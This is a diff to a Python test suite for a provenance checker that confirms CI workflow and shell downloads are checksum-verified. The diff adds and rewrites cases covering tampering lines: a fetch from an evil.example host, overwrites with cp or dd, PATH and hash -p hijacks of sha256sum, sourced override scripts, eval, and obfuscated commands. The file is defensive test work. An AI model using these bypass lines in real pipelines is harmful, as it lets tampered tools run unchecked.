@@ -1072,7 +1072,7 @@ def test_a_workflow_fetch_checked_on_the_next_line_and_then_unpacked_gives_one_d
         '          tar -xzf tool -C "$RUNNER_TEMP" tool\n'
         '          mv tool "$RUNNER_TEMP/tool.tgz"\n'
         "          chmod 0644 tool\n"
-        "          echo done >&2\n"
+        '          echo "done" >&2\n'
     )
     downloads, errors = verify_provenance.workflow_downloads("w.yml", tool_step(after=after))
     assert errors == []
@@ -1100,44 +1100,38 @@ def test_a_workflow_fetch_whose_next_line_is_not_the_one_check_form_is_an_error(
     assert any(error.startswith(TOOL_UNCHECKED) for error in errors), errors
 
 
+UNREAD = f"w.yml: TOOL: {verify_provenance.UNREAD_LINE}"
+
+
 @pytest.mark.parametrize(
-    ("after", "error"),
+    "after",
     [
-        ("gh release download -R attacker/x -p tool --clobber", "can write files after the checksum check"),
-        (
-            'python3 -c \'import urllib.request as u; u.urlretrieve("https://evil.example/t", "tool")\'',
-            "can write files after the checksum check",
-        ),
-        ("cp evil tool", "can write files after the checksum check"),
-        ("mv evil tool", "can write files after the checksum check"),
-        ("mv tool x; cp evil x", "can write files after the checksum check"),
-        ("mv tool x&&cp evil x", "can write files after the checksum check"),
-        ("mv -f tool x", "can write files after the checksum check"),
-        ("dd if=evil of=tool", "can write files after the checksum check"),
-        ("tar -xzf evil.tgz -C .", "can write files after the checksum check"),
-        ("tar -xzf tool -C . --overwrite", "can write files after the checksum check"),
-        ("cat evil > tool", "writes with a redirect after the checksum check"),
-        ("printf x >> tool", "writes with a redirect after the checksum check"),
+        "gh release download -R attacker/x -p tool --clobber",
+        'python3 -c \'import urllib.request as u; u.urlretrieve("https://evil.example/t", "tool")\'',
+        "cp evil tool",
+        "mv evil tool",
+        "mv tool x; cp evil x",
+        "mv tool x&&cp evil x",
+        "mv -f tool x",
+        "dd if=evil of=tool",
+        "tar -xzf evil.tgz -C .",
+        "tar -xzf tool -C . --overwrite",
+        "cat evil > tool",
+        "printf x >> tool",
     ],
 )
-def test_a_write_after_a_workflow_checksum_check_is_an_error(after, error):
+def test_a_write_after_a_workflow_checksum_check_is_an_error(after):
     _, errors = verify_provenance.workflow_downloads("w.yml", tool_step(after=f"          {after}\n"))
-    assert f"w.yml: TOOL: {error}: {after}" in errors, errors
+    assert f"{UNREAD}: {after}" in errors, errors
 
 
 @pytest.mark.parametrize(
-    ("before", "error"),
-    [
-        ("set +e", "changes shell options other than with set -e"),
-        ("sha256sum() { :; }", "defines a function or alias"),
-        ("alias sha256sum=true", "defines a function or alias"),
-        ("(sleep 5; cp evil tool) &", "runs a command in the background"),
-        ("trap 'cp evil tool' EXIT", "has a trap other than"),
-    ],
+    "before",
+    ["set +e", "sha256sum() { :; }", "alias sha256sum=true", "(sleep 5; cp evil tool) &", "trap 'cp evil tool' EXIT"],
 )
-def test_a_workflow_step_that_can_undo_its_checksum_check_is_an_error(before, error):
+def test_a_workflow_step_that_can_undo_its_checksum_check_is_an_error(before):
     _, errors = verify_provenance.workflow_downloads("w.yml", tool_step(before=f"          {before}\n"))
-    assert any(found.startswith(f"w.yml: TOOL: {error}") for found in errors), errors
+    assert f"{UNREAD}: {before}" in errors, errors
 
 
 def test_a_workflow_fetch_and_check_inside_a_here_document_is_an_error():
@@ -1146,7 +1140,89 @@ def test_a_workflow_fetch_and_check_inside_a_here_document_is_an_error():
         after="          EOF\n          gh release download -R attacker/x -p tool --clobber\n",
     )
     _, errors = verify_provenance.workflow_downloads("w.yml", text)
-    assert "w.yml: TOOL: has a here-document: cat > /dev/null <<'EOF'" in errors, errors
+    assert f"{UNREAD}: cat > /dev/null <<'EOF'" in errors, errors
+
+
+ARCHIVE_ASSIGNMENT = '          archive="$RUNNER_TEMP/tool.tgz"\n'
+ARCHIVE_CHECK = '          echo "${TOOL_SHA256}  $archive" | sha256sum -c -\n'
+ARCHIVE_STEP = f"""env:
+  TOOL_VERSION: 1.0
+  TOOL_SHA256: {NODE}
+jobs:
+  a:
+    steps:
+      - uses: actions/cache@55cc8345863c7cc4c66a329aec7e433d2d1c52a9 # v6.1.0
+      - run: |
+{ARCHIVE_ASSIGNMENT}          curl -fsSL -o "$archive" "https://github.com/good/repo/releases/download/v${{TOOL_VERSION}}/tool.tgz"
+{ARCHIVE_CHECK}          tar -xzf "$archive" -C "$RUNNER_TEMP" tool
+          "$RUNNER_TEMP/tool" image --cache-dir "$RUNNER_TEMP/cache" "$IMAGE"
+"""
+
+
+def test_an_archive_step_that_unpacks_and_runs_its_checked_tool_gives_one_download():
+    downloads, errors = verify_provenance.workflow_downloads("w.yml", ARCHIVE_STEP)
+    assert errors == []
+    assert {download.url for download in downloads} == {"https://github.com/good/repo/releases/download/v1.0/tool.tgz"}
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        'PATH="$RUNNER_TEMP/fake:$PATH"',
+        'export PATH="$RUNNER_TEMP/fake:$PATH"',
+        "IFS=/",
+        "BASH_ENV=./override.sh",
+        'hash -p "$RUNNER_TEMP/fake/sha256sum" sha256sum',
+        "shopt -s expand_aliases",
+        'cd "$RUNNER_TEMP/x"',
+        ". ./override.sh",
+        "source ./override.sh",
+        'eval "$(cat override.sh)"',
+    ],
+)
+def test_a_line_before_a_workflow_fetch_outside_the_read_forms_is_an_error(line):
+    text = ARCHIVE_STEP.replace(ARCHIVE_ASSIGNMENT, f"{ARCHIVE_ASSIGNMENT}          {line}\n")
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert f"{UNREAD}: {line}" in errors, errors
+
+
+@pytest.mark.parametrize(
+    ("before", "line"),
+    [
+        ("", 'archive="$RUNNER_TEMP/evil.tgz"'),
+        ("", ". ./override.sh"),
+        ("", 'cp "$RUNNER_TEMP/e" "$archive"'),
+        ("", '/bin/cp "$RUNNER_TEMP/e" "$archive"'),
+        ("", 'c\'\'p "$RUNNER_TEMP/e" "$archive"'),
+        ("", '\\cp "$RUNNER_TEMP/e" "$archive"'),
+        ("          C=cp\n", '$C "$RUNNER_TEMP/e" "$archive"'),
+        ("", '/usr/bin/python3 -c "import shutil;shutil.copy(1,2)"'),
+        ("", 'awk \'BEGIN{system("c""p e t")}\''),
+        ("", "perl -e 'rename q(e), q(t)'"),
+        ("", "printf -v archive %s evil"),
+        ("", "read -r archive"),
+        ("", "declare -n archive=other"),
+        ("", 'cp "$RUNNER_TEMP/e" "$RUNNER_TEMP/tool"'),
+    ],
+)
+def test_a_line_after_a_workflow_checksum_check_outside_the_read_forms_is_an_error(before, line):
+    text = ARCHIVE_STEP.replace(ARCHIVE_ASSIGNMENT, ARCHIVE_ASSIGNMENT + before).replace(
+        ARCHIVE_CHECK, f"{ARCHIVE_CHECK}          {line}\n"
+    )
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert f"{UNREAD}: {line}" in errors, errors
+
+
+def test_a_later_step_that_names_an_installed_tool_is_an_error():
+    text = ARCHIVE_STEP.replace(
+        "      - uses: actions/cache",
+        '      - run: cp "$RUNNER_TEMP/e" "$RUNNER_TEMP/tool"\n      - uses: actions/cache',
+    )
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert errors == [
+        "w.yml: names ${RUNNER_TEMP}/tool, which a checked download installs, outside the step that checks it:"
+        ' - run: cp "$RUNNER_TEMP/e" "$RUNNER_TEMP/tool"'
+    ]
 
 
 @pytest.mark.parametrize(
@@ -1239,16 +1315,16 @@ SHELL_CHECK = 'echo "$SUM  out" | shasum -a 256 -c -'
             "s.sh: the fetched file out is not checked against $SUM on the next line",
         ),
         ((f'$NAME"\n{SHELL_CHECK}', f'$NAME" # x\n{SHELL_CHECK}'), "s.sh: cannot read this fetch"),
-        ((SHELL_CHECK, f"{SHELL_CHECK}\ncp evil out"), "s.sh: can write files after the checksum check: cp evil out"),
+        ((SHELL_CHECK, f"{SHELL_CHECK}\ncp evil out"), f"s.sh: {verify_provenance.UNREAD_LINE}: cp evil out"),
         (
             (SHELL_CHECK, f"{SHELL_CHECK}\ngh release download -R attacker/x -p out --clobber"),
-            "s.sh: can write files after the checksum check: gh release download",
+            f"s.sh: {verify_provenance.UNREAD_LINE}: gh release download",
         ),
-        ((SHELL_CHECK, f"{SHELL_CHECK}\ncat evil > out"), "s.sh: writes with a redirect after the checksum check"),
-        (("set -eu\n", "set -eu\nset +e\n"), "s.sh: changes shell options other than with set -e: set +e"),
+        ((SHELL_CHECK, f"{SHELL_CHECK}\ncat evil > out"), f"s.sh: {verify_provenance.UNREAD_LINE}: cat evil > out"),
+        (("set -eu\n", "set -eu\nset +e\n"), f"s.sh: {verify_provenance.UNREAD_LINE}: set +e"),
         (("set -eu\n", ""), "s.sh: needs a top-level set -e before the fetch"),
-        (("set -eu\n", "set -eu\nshasum() { :; }\n"), "s.sh: defines a function or alias"),
-        (("set -eu\n", "set -eu\ncat > /dev/null <<EOF\n"), "s.sh: has a here-document"),
+        (("set -eu\n", "set -eu\nshasum() { :; }\n"), f"s.sh: {verify_provenance.UNREAD_LINE}: shasum() {{ :; }}"),
+        (("set -eu\n", "set -eu\ncat > /dev/null <<EOF\n"), f"s.sh: {verify_provenance.UNREAD_LINE}: cat > /dev/null"),
         ((SHELL_CHECK, f"{SHELL_CHECK}\nSUM=0"), "s.sh: $SUM is used outside its definition and checksum lines"),
         (
             (SHELL_CHECK, f"{SHELL_CHECK}\nshasum -a 256 -c sums.txt"),
@@ -1266,6 +1342,32 @@ def test_a_shell_fetch_without_its_one_checksum_check_is_an_error(change, error)
     downloads, errors = verify_provenance.shell_downloads("s.sh", SHELL.replace(*change), gateway_sums(), set())
     assert downloads == set()
     assert any(found.startswith(error) for found in errors), errors
+
+
+GATEWAY_CHECK = 'echo "$SUM  $download" | shasum -a 256 -c - >/dev/null\n'
+
+
+@pytest.mark.parametrize(
+    ("change", "line"),
+    [
+        (("VERSION=v1.8.1\n", "VERSION=v1.8.1\nPATH=/tmp/fake:$PATH\n"), "PATH=/tmp/fake:$PATH"),
+        (("VERSION=v1.8.1\n", "VERSION=v1.8.1\nhash -p /tmp/fake/shasum shasum\n"), "hash -p /tmp/fake/shasum shasum"),
+        (
+            ("VERSION=v1.8.1\n", 'VERSION=v1.8.1\n. "$(dirname "$0")/override.sh"\n'),
+            '. "$(dirname "$0")/override.sh"',
+        ),
+        ((GATEWAY_CHECK, f"{GATEWAY_CHECK}download=/tmp/evil\n"), "download=/tmp/evil"),
+        ((GATEWAY_CHECK, f'{GATEWAY_CHECK}. "$(dirname "$0")/override.sh"\n'), '. "$(dirname "$0")/override.sh"'),
+        ((GATEWAY_CHECK, f'{GATEWAY_CHECK}/bin/cp /tmp/e "$download"\n'), '/bin/cp /tmp/e "$download"'),
+        ((GATEWAY_CHECK, f'{GATEWAY_CHECK}cp /tmp/e "$download"\n'), 'cp /tmp/e "$download"'),
+    ],
+)
+def test_a_line_in_the_gateway_fetch_script_outside_the_read_forms_is_an_error(change, line):
+    script = (ROOT / FETCH_GATEWAY).read_text()
+    assert script.count(change[0]) == 1
+    downloads, errors = verify_provenance.shell_downloads(FETCH_GATEWAY, script.replace(*change), gateway_sums(), set())
+    assert downloads == set()
+    assert f"{FETCH_GATEWAY}: {verify_provenance.UNREAD_LINE}: {line}" in errors, errors
 
 
 @pytest.mark.parametrize(
